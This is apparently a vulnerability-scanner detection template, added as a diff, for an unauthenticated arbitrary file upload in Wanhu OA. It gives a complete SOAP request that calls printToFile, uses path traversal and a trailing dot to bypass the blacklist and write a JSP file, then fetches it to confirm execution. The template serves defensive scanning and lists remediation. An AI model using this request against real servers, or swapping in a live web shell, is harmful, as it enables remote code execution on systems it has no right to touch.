@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-wanhu-filetest-upload
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /defaultroot/services/FileTest;1.js
+    Headers: "SOAPAction: \"\"\nContent-Type: text/xml;charset=UTF-8"
+    PostData: "<soapenv:Envelope\r\n    xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\"\r\n    xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\"\r\n    xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"\r\n    xmlns:util=\"http://com.whir.ezoffice.ezform.util.StringUtil\"\r\n    xmlns:soapenc=\"http://schemas.xmlsoap.org/soap/encoding/\">\r\n    <soapenv:Header/>\r\n    <soapenv:Body>\r\n        <util:printToFile soapenv:encodingStyle=\"http://schemas.xmlsoap.org/soap/encoding/\">\r\n            <fileName xsi:type=\"soapenc:string\">../server/oa/deploy/defaultroot.war/public/upload/ts7381ys.jsp.</fileName>\r\n            <content xsi:type=\"soapenc:string\">&lt;%out.print(1234*1234);%&gt;</content>\r\n        </util:printToFile>\r\n    </soapenv:Body>\r\n</soapenv:Envelope>"
+    AdditionalParams: ''
+    Remark: 'StringUtil.printToFile SOAP 写文件到 public/upload/，尾部 . 绕过黑名单'
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /defaultroot/public/upload/ts7381ys.jsp
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '回取写入的 JSP，验证解析执行输出 1234*1234'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: '1522756'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: soap
+    Logic: 'and'
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+Fingerprint: '万户OA'
+Lang: [java]
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户 OA FileTest 服务任意文件上传（SOAP 写 JSP）
+    Description: |
+      万户 OA ezform 的 StringService（FileTest;1.js）SOAP 接口暴露 printToFile 方法，攻击者可未授权向 defaultroot.war/public/upload/ 写入任意内容，文件名尾部加 . 绕过后缀黑名单后仍被 JSP 解析。
+      判定依据：第 1 步写入仅输出 1234*1234 的 JSP，第 2 步回取；响应包含 1522756 计算结果即证明写文件且被解析执行。
+      已知边界：面向 /defaultroot/ 路径部署且 upload 目录可解析 JSP 的版本；已修补（删除 printToFile 暴露）的环境不命中。
+    Solution: |
+      升级万户 OA 补丁；禁用/鉴权 StringUtil SOAP 服务；上传目录禁用脚本解析。
+    AffectedProducts: 万户 OA（ezoffice）
+  en:
+    Name: Wanhu OA FileTest Service Arbitrary File Upload (SOAP)
+    Description: |
+      The StringService SOAP endpoint (FileTest;1.js) of Wanhu OA exposes printToFile, allowing unauthenticated writes into defaultroot.war/public/upload/; a trailing dot bypasses the suffix blacklist while still parsed as JSP.
+      Detection: step 1 writes a JSP printing 1234*1234, step 2 fetches it; 1522756 in the response proves write plus execution.
+      Limits: /defaultroot/ deployments with script-enabled upload dir; patched environments do not match.
+    Solution: |
+      Apply Wanhu patch; disable or gate the StringUtil SOAP service; disable script parsing in upload dirs.
+    AffectedProducts: Wanhu OA
